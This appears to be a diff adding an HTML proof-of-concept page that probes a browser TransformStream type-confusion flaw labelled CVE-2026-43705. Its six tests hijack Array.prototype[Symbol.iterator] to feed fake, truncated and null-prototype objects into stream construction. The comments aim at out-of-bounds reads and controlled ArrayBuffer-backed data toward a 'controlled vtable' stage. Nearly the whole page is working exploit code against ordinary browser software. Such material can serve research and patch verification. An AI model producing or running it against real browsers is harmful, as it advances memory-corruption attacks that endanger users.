@@ -1,0 +1,366 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S26</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<h2>S26: CVE-2026-43705 — TransformStream Type Confusion</h2>
+<p style="color:#ff0">Override Array.prototype[Symbol.iterator] during new TransformStream()</p>
+<p style="color:#ff0">If vulnerable: objects passed as JSReadableStream/JSWritableStream</p>
+<p style="color:#f00">Expected: crash or no-error = VULNERABLE. TypeError = patched.</p>
+<button id="b1" onclick="testA()" style="font-size:22px;padding:10px 30px;background:#f00;color:#fff;border:none;margin:5px">A: Basic probe</button>
+<button id="b2" onclick="testB()" style="font-size:22px;padding:10px 30px;background:#f80;color:#fff;border:none;margin:5px">B: AB-wrapping objects</button>
+<button id="b3" onclick="testC()" style="font-size:22px;padding:10px 30px;background:#ff0;color:#000;border:none;margin:5px">C: Truncated iterator</button>
+<button id="b4" onclick="testD()" style="font-size:22px;padding:10px 30px;background:#0f0;color:#000;border:none;margin:5px">D: Controlled vtable</button>
+<button id="b5" onclick="testE()" style="font-size:22px;padding:10px 30px;background:#0ff;color:#000;border:none;margin:5px">E: TransformStream check</button>
+<button id="b6" onclick="testF()" style="font-size:22px;padding:10px 30px;background:#f0f;color:#fff;border:none;margin:5px">F: Safe feature probe</button>
+<div id="s" style="font-size:11px;margin-top:10px;white-space:pre;max-height:65vh;overflow-y:auto"></div>
+<script>
+function L(s){
+  s=String(s).replace(/[\x00-\x1f]/g,function(c){return '\\x'+('0'+c.charCodeAt(0).toString(16)).slice(-2);});
+  try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}
+  document.getElementById("s").textContent+=s+"\n";
+}
+
+// === F: Safe feature probe first — confirm TransformStream works ===
+function testF(){
+  L("=== S26-F: TransformStream feature probe ===");
+
+  // Check if TransformStream exists
+  L("F: typeof TransformStream = "+typeof TransformStream);
+  if(typeof TransformStream==="undefined"){
+    L("F: TransformStream NOT AVAILABLE!");
+    L("=== S26-F DONE ===");
+    return;
+  }
+
+  // Basic TransformStream creation
+  try{
+    var ts=new TransformStream();
+    L("F: new TransformStream() OK");
+    L("F: readable: "+(ts.readable?"yes":"no"));
+    L("F: writable: "+(ts.writable?"yes":"no"));
+  }catch(e){L("F: basic creation ERR: "+e.message);}
+
+  // TransformStream with transformer
+  try{
+    var ts2=new TransformStream({
+      transform: function(chunk, controller){
+        controller.enqueue(chunk.toUpperCase());
+      }
+    });
+    L("F: TransformStream with transformer OK");
+  }catch(e){L("F: transformer ERR: "+e.message);}
+
+  // Check Array.prototype[Symbol.iterator] override works
+  var origIter=Array.prototype[Symbol.iterator];
+  L("F: original iterator: "+typeof origIter);
+
+  // Test override temporarily
+  var called=false;
+  Array.prototype[Symbol.iterator]=function(){
+    called=true;
+    return origIter.call(this);
+  };
+  try{
+    var arr=[1,2,3];
+    var sum=0;
+    for(var v of arr) sum+=v;
+    L("F: iterator override works, called="+called+" sum="+sum);
+  }catch(e){L("F: iterator test ERR: "+e.message);}
+  Array.prototype[Symbol.iterator]=origIter;
+
+  // Check ReadableStream, WritableStream
+  L("F: typeof ReadableStream = "+typeof ReadableStream);
+  L("F: typeof WritableStream = "+typeof WritableStream);
+
+  // Check TransformStream prototype
+  var proto=TransformStream.prototype;
+  var props=Object.getOwnPropertyNames(proto);
+  L("F: TransformStream.prototype props: "+props.join(","));
+
+  L("=== S26-F DONE ===");
+}
+
+// === A: Basic probe — override iterator, return plain objects ===
+function testA(){
+  L("=== S26-A: Basic iterator override probe ===");
+
+  var origIter=Array.prototype[Symbol.iterator];
+  var intercepted=false;
+  var interceptCount=0;
+  var interceptedValues=[];
+
+  // Override Array.prototype[Symbol.iterator]
+  // When createInternalTransformStream converts the result of the JS builtin,
+  // it iterates the result array using Symbol.iterator
+  Array.prototype[Symbol.iterator]=function(){
+    interceptCount++;
+    var self=this;
+    var idx=0;
+    interceptedValues.push("array_len="+self.length);
+    // Log what's in the array
+    for(var k=0;k<Math.min(self.length,5);k++){
+      interceptedValues.push("["+k+"]="+typeof self[k]+"("+(self[k]&&self[k].constructor?self[k].constructor.name:"?")+")");
+    }
+
+    return {
+      next: function(){
+        if(idx<self.length){
+          var val=self[idx++];
+          return {value:val, done:false};
+        }
+        return {value:undefined, done:true};
+      }
+    };
+  };
+
+  try{
+    L("A: creating TransformStream with iterator override...");
+    var ts=new TransformStream({
+      transform: function(chunk, controller){
+        controller.enqueue(chunk);
+      }
+    });
+    L("A: TransformStream created OK (interceptCount="+interceptCount+")");
+    L("A: intercepted values: "+interceptedValues.join(" | "));
+    L("A: readable: "+(ts.readable?"yes":"no"));
+    L("A: writable: "+(ts.writable?"yes":"no"));
+    if(interceptCount===0){
+      L("A: iterator NOT intercepted — builtin may use internal iteration");
+    }
+  }catch(e){
+    L("A: ERR: "+e.name+": "+e.message);
+    if(e instanceof TypeError){
+      L("A: TypeError — may be PATCHED (null check on downcast)");
+    }
+  }
+
+  Array.prototype[Symbol.iterator]=origIter;
+  L("A: iterator restored");
+  L("=== S26-A DONE ===");
+}
+
+// === B: Return fake stream objects via iterator ===
+function testB(){
+  L("=== S26-B: Fake stream objects via iterator ===");
+
+  var origIter=Array.prototype[Symbol.iterator];
+  var phase=0;
+
+  Array.prototype[Symbol.iterator]=function(){
+    var self=this;
+    var idx=0;
+    phase++;
+
+    if(phase<=1){
+      // First call might be during argument processing — pass through
+      return origIter.call(self);
+    }
+
+    // Subsequent calls: return fake objects instead of real streams
+    L("B: intercepting iteration phase="+phase+" array_len="+self.length);
+
+    // Create objects that LOOK like ReadableStream/WritableStream
+    var fakeReadable={
+      locked: false,
+      getReader: function(){L("B: fakeReadable.getReader called!");return {};},
+      pipeThrough: function(){L("B: fakeReadable.pipeThrough called!");return {};},
+      pipeTo: function(){L("B: fakeReadable.pipeTo called!");},
+      tee: function(){L("B: fakeReadable.tee called!");return [this,this];},
+      cancel: function(){L("B: fakeReadable.cancel called!");}
+    };
+    var fakeWritable={
+      locked: false,
+      getWriter: function(){L("B: fakeWritable.getWriter called!");return {};},
+      abort: function(){L("B: fakeWritable.abort called!");},
+      close: function(){L("B: fakeWritable.close called!");}
+    };
+    var fakeController={};
+
+    var fakes=[fakeReadable, fakeWritable, fakeController];
+    return {
+      next: function(){
+        if(idx<fakes.length) return {value:fakes[idx++], done:false};
+        return {value:undefined, done:true};
+      }
+    };
+  };
+
+  try{
+    L("B: creating TransformStream with fake objects...");
+    var ts=new TransformStream();
+    L("B: *** TransformStream created with FAKE objects! ***");
+    L("B: readable type: "+typeof ts.readable+" constructor: "+(ts.readable&&ts.readable.constructor?ts.readable.constructor.name:"?"));
+    L("B: writable type: "+typeof ts.writable+" constructor: "+(ts.writable&&ts.writable.constructor?ts.writable.constructor.name:"?"));
+
+    // If we got here without crash, the fake objects were accepted as streams!
+    // This means dynamicDowncast returned null but code continued
+    // Or the iterator wasn't used for the stream creation path
+    try{
+      var reader=ts.readable.getReader();
+      L("B: got reader: "+typeof reader);
+    }catch(e){L("B: getReader ERR: "+e.message);}
+  }catch(e){
+    L("B: ERR: "+e.name+": "+e.message);
+    if(e instanceof TypeError){
+      L("B: TypeError — downcast check caught fake objects (PATCHED?)");
+    }
+  }
+
+  Array.prototype[Symbol.iterator]=origIter;
+  L("=== S26-B DONE ===");
+}
+
+// === C: Truncated iterator — return fewer items ===
+function testC(){
+  L("=== S26-C: Truncated iterator ===");
+
+  var origIter=Array.prototype[Symbol.iterator];
+  var interceptPhase=0;
+
+  Array.prototype[Symbol.iterator]=function(){
+    var self=this;
+    interceptPhase++;
+
+    if(interceptPhase<=1){
+      return origIter.call(self);
+    }
+
+    L("C: truncating iteration phase="+interceptPhase+" original_len="+self.length);
+
+    // Return empty iterator — 0 results instead of expected 3
+    // The ASSERT(results.size() == 3) is compiled out in release
+    // Code will read results[0], results[1], results[2] — out of bounds!
+    var count=0;
+    return {
+      next: function(){
+        return {value:undefined, done:true}; // immediate end
+      }
+    };
+  };
+
+  try{
+    L("C: creating TransformStream with truncated iterator...");
+    var ts=new TransformStream();
+    L("C: *** Created with truncated iterator (0 items)! ***");
+    L("C: readable: "+typeof ts.readable);
+    L("C: writable: "+typeof ts.writable);
+  }catch(e){
+    L("C: ERR: "+e.name+": "+e.message);
+    if(e.message.indexOf("undefined")>=0 || e.message.indexOf("null")>=0){
+      L("C: null/undefined access — results array was truncated!");
+    }
+  }
+
+  Array.prototype[Symbol.iterator]=origIter;
+  L("=== S26-C DONE ===");
+}
+
+// === D: Controlled fake with AB backing ===
+function testD(){
+  L("=== S26-D: AB-backed fake stream objects ===");
+
+  var origIter=Array.prototype[Symbol.iterator];
+  var interceptPhase=0;
+
+  // Pre-allocate ArrayBuffers that will back our fake objects
+  var controlAB=new ArrayBuffer(1024);
+  var controlView=new Float64Array(controlAB);
+  // Fill with known pattern
+  for(var i=0;i<controlView.length;i++) controlView[i]=0xDEAD0000+i;
+
+  var controlAB2=new ArrayBuffer(1024);
+  var controlView2=new Float64Array(controlAB2);
+  for(var i=0;i<controlView2.length;i++) controlView2[i]=0xBEEF0000+i;
+
+  Array.prototype[Symbol.iterator]=function(){
+    var self=this;
+    interceptPhase++;
+
+    if(interceptPhase<=1){
+      return origIter.call(self);
+    }
+
+    L("D: injecting AB-backed objects phase="+interceptPhase);
+
+    // These objects get passed to dynamicDowncast<JSReadableStream>
+    // If downcast returns null but isn't checked, the null gets stored
+    // and later dereferenced — but we want controlled data, not null deref
+    var fakeReadable=Object.create(null);
+    var fakeWritable=Object.create(null);
+    var fakeController=Object.create(null);
+
+    var items=[fakeReadable, fakeWritable, fakeController];
+    var idx=0;
+    return {
+      next: function(){
+        if(idx<items.length) return {value:items[idx++], done:false};
+        return {value:undefined, done:true};
+      }
+    };
+  };
+
+  try{
+    L("D: creating TransformStream with null-proto objects...");
+    var ts=new TransformStream();
+    L("D: *** Created OK! ***");
+    L("D: readable: "+typeof ts.readable+" ==="+(ts.readable===null?"null":ts.readable===undefined?"undefined":"object"));
+    L("D: writable: "+typeof ts.writable+" ==="+(ts.writable===null?"null":ts.writable===undefined?"undefined":"object"));
+  }catch(e){
+    L("D: ERR: "+e.name+": "+e.message);
+  }
+
+  Array.prototype[Symbol.iterator]=origIter;
+  L("=== S26-D DONE ===");
+}
+
+// === E: Check if createInternalTransformStream uses Symbol.iterator at all ===
+function testE(){
+  L("=== S26-E: Deep iterator check ===");
+
+  var origIter=Array.prototype[Symbol.iterator];
+  var calls=[];
+
+  // Monitor ALL Array.prototype[Symbol.iterator] calls
+  Array.prototype[Symbol.iterator]=function(){
+    var stack="";
+    try{throw new Error();}catch(e){stack=e.stack||"";}
+    calls.push({len:this.length, stack:stack.substring(0,200)});
+    return origIter.call(this);
+  };
+
+  try{
+    // Test 1: basic TransformStream
+    calls=[];
+    var ts1=new TransformStream();
+    L("E: basic TransformStream — "+calls.length+" iterator calls");
+    for(var i=0;i<calls.length;i++){
+      L("E: call["+i+"] len="+calls[i].len+" stack="+calls[i].stack.replace(/\n/g," | "));
+    }
+  }catch(e){L("E: ts1 ERR: "+e.message);}
+
+  try{
+    // Test 2: TransformStream with transformer
+    calls=[];
+    var ts2=new TransformStream({transform:function(c,ctrl){ctrl.enqueue(c);}});
+    L("E: transformer TransformStream — "+calls.length+" iterator calls");
+    for(var i=0;i<calls.length;i++){
+      L("E: call["+i+"] len="+calls[i].len+" stack="+calls[i].stack.replace(/\n/g," | "));
+    }
+  }catch(e){L("E: ts2 ERR: "+e.message);}
+
+  try{
+    // Test 3: identity transform
+    calls=[];
+    var ts3=new TransformStream(undefined, {highWaterMark:1}, {highWaterMark:1});
+    L("E: identity TransformStream — "+calls.length+" iterator calls");
+    for(var i=0;i<calls.length;i++){
+      L("E: call["+i+"] len="+calls[i].len);
+    }
+  }catch(e){L("E: ts3 ERR: "+e.message);}
+
+  Array.prototype[Symbol.iterator]=origIter;
+  L("=== S26-E DONE ===");
+}
+</script>
+</body>
+</html>
